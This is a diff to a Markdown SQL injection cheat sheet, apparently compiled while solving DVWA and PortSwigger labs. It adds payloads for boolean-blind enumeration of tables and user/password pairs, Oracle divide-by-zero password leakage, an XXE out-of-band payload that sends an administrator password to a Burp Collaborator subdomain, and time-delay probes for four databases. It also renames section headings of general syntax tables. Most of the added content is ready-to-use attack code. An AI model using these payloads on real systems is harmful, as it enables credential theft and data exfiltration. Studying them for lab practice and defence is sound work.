@@ -1,10 +1,74 @@
 # 🌶️ SQLi Payload Cheat Sheet: DBs Folded fr fr
 
-Welcome to the absolute holy grail of SQL injection cheat sheets. If a database exists, this cheat sheet has the exact codes to make it fold, leak data, or call home. All structured, formatted, and ready to use. Safe for testing, no cap!
+A quick-reference cheat sheet of the exact SQL injection payloads, conditional statements, and XML bypasses I documented while solving these labs. Safe to use for quick reference during testing and learning!
 
 ---
 
-## 1. 🔗 String Concatenation
+## 🧪 Faizan's Custom Lab Exploitation Payloads (DVWA & Active Attacks)
+These are my exact customized payloads used to successfully exploit the live labs:
+
+### 📊 1. MySQL Boolean-Based Probing (DVWA)
+*   **Table Count Check:**
+    ```sql
+    1' and (select count(table_name) from information_schema.tables where table_schema=database())>1#
+    ```
+*   **Table Substring Probing (Finding 'guestbook', 'users'):**
+    ```sql
+    1' and substring((select table_name from information_schema.tables where table_schema=database() limit 0,1),1,1)='a'#
+    ```
+*   **Column Count Check (for 'users' table):**
+    ```sql
+    1' and (select count(column_name) from information_schema.columns where table_schema=database() and table_name='users' limit 0,1)>'1'#
+    ```
+*   **Exfiltration Length Check (Concatenated credentials):**
+    ```sql
+    1' and length((select group_concat(concat(user,0x2d,password)) from users))>200#
+    ```
+*   **Master Concatenated Character Exfiltration:**
+    ```sql
+    1' AND SUBSTRING((SELECT GROUP_CONCAT(concat(user,0x2d,password)) FROM users), 1, 1) = 'a' -- +
+    ```
+
+### 🛑 2. Oracle Divide-by-Zero Conditional Errors (PortSwigger)
+*   **Condition Tester (Divide-by-Zero):**
+    ```sql
+    UgKz1orRXPh9Tcs9'||(SELECT CASE WHEN (1=1) THEN TO_CHAR(1/0) ELSE '' END FROM dual)||'
+    ```
+*   **Char-by-Char Password Leakage:**
+    ```sql
+    UgKz1orRXPh9Tcs9'||(SELECT CASE WHEN SUBSTR(password,1,1)='a' THEN TO_CHAR(1/0) ELSE '' END FROM users WHERE username='administrator')||'
+    ```
+
+### 🦉 3. Oracle Out-of-Band Exfiltration (DNS Leak)
+*   **XXE DNS Trigger (Leaking admin password to Burp Collaborator):**
+    ```sql
+    x'+UNION+SELECT+EXTRACTVALUE(xmltype('<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE root [<!ENTITY % remote SYSTEM "http://'||(SELECT password FROM users WHERE username='administrator')||'.BURP-COLLABORATOR-SUBDOMAIN/">%remote;]>'),'/l')+FROM+dual--
+    ```
+
+### ⏱️ 4. Active Time-Based Delays
+*   **PostgreSQL:**
+    ```sql
+    '; SELECT pg_sleep(10)--
+    ```
+*   **MySQL:**
+    ```sql
+    ' OR sleep(10)#
+    ```
+*   **SQL Server:**
+    ```sql
+    '; WAITFOR DELAY '0:0:10'--
+    ```
+*   **Oracle:**
+    ```sql
+    '||dbms_pipe.receive_message('a',10)--
+    ```
+
+---
+
+## 🔍 General SQLi Reference Tables
+General SQLi syntax across Oracle, Microsoft, PostgreSQL, and MySQL.
+
+### 🔗 1. String Concatenation
 Glueing multiple strings together like a boss.
 
 | Database | Syntax |
@@ -16,7 +80,7 @@ Glueing multiple strings together like a boss.
 
 ---
 
-## ✂️ 2. Substrings (Extracting Part of a String)
+### ✂️ 2. Substrings (Extracting Part of a String)
 Extracting characters char-by-char (1-based index). The following returns `ba` from `foobar`:
 
 | Database | Syntax |
@@ -28,7 +92,7 @@ Extracting characters char-by-char (1-based index). The following returns `ba` f
 
 ---
 
-## 💬 3. Comments (Cutting Off the Rest of the Query)
+### 💬 3. Comments (Cutting Off the Rest of the Query)
 Truncate the query to get rid of whatever annoying junk the application appends after your input.
 
 | Database | Syntax |
@@ -40,7 +104,7 @@ Truncate the query to get rid of whatever annoying junk the application appends 
 
 ---
 
-## ℹ️ 4. Gathering Database Version
+### ℹ️ 4. Gathering Database Version
 Finding out what version the database is running. Highly important before crafting advanced exploits.
 
 | Database | Syntax |
@@ -52,7 +116,7 @@ Finding out what version the database is running. Highly important before crafti
 
 ---
 
-## 📁 5. Enumerating Database Schema (Database Contents)
+### 📁 5. Enumerating Database Schema (Database Contents)
 Mapping out all tables and columns from the database's internal registry.
 
 | Database | Discover Tables | Discover Columns in Table |
@@ -66,7 +130,7 @@ Mapping out all tables and columns from the database's internal registry.
 
 ---
 
-## 🛑 6. Conditional Errors
+### 🛑 6. General Conditional Errors
 Testing conditions by forcing the database to crash/throw a 500 error if your guess is True.
 
 *   **Oracle:**
@@ -88,7 +152,7 @@ Testing conditions by forcing the database to crash/throw a 500 error if your gu
 
 ---
 
-## 📢 7. Extracting Data via Visible Error Messages (Error-Based SQLi)
+### 📢 7. Extracting Data via Visible Error Messages (Error-Based SQLi)
 Forcing the database to leak sensitive strings directly inside the error text returned to the screen.
 
 *   **Microsoft (SQL Server):**
@@ -109,7 +173,7 @@ Forcing the database to leak sensitive strings directly inside the error text re
 
 ---
 
-## 🥞 8. Batched (or Stacked) Queries
+### 🥞 8. Batched (or Stacked) Queries
 Executing multiple, independent SQL statements in a single parameter string. Ideal for triggering blind delays or DNS resolutions.
 
 *   **Oracle:** Does not support batched/stacked queries.
@@ -130,7 +194,7 @@ Executing multiple, independent SQL statements in a single parameter string. Ide
 
 ---
 
-## ⏱️ 9. Unconditional Time Delays (10 Seconds)
+### ⏱️ 9. Unconditional Time Delays (10 Seconds)
 Forcing the database thread to pause execution synchronously for 10 seconds.
 
 | Database | Syntax |
@@ -142,7 +206,7 @@ Forcing the database thread to pause execution synchronously for 10 seconds.
 
 ---
 
-## ⏳ 10. Conditional Time Delays
+### ⏳ 10. Conditional Time Delays
 Pausing backend execution only if a specific boolean guess is True.
 
 *   **Oracle:**
@@ -164,7 +228,7 @@ Pausing backend execution only if a specific boolean guess is True.
 
 ---
 
-## 📡 11. DNS Lookup (Triggering Out-of-Band Calls)
+### 📡 11. DNS Lookup (Triggering Out-of-Band Calls)
 Forcing the database to resolve an external DNS address using Burp Collaborator to confirm SQLi existence.
 
 *   **Oracle:**
@@ -192,7 +256,7 @@ Forcing the database to resolve an external DNS address using Burp Collaborator 
 
 ---
 
-## 📡📶 12. DNS Lookup with Data Exfiltration (DNS Leak)
+### 📡📶 12. DNS Lookup with Data Exfiltration (DNS Leak)
 Stealing query results directly inside the resolved subdomain of an out-of-band request.
 
 *   **Oracle:**
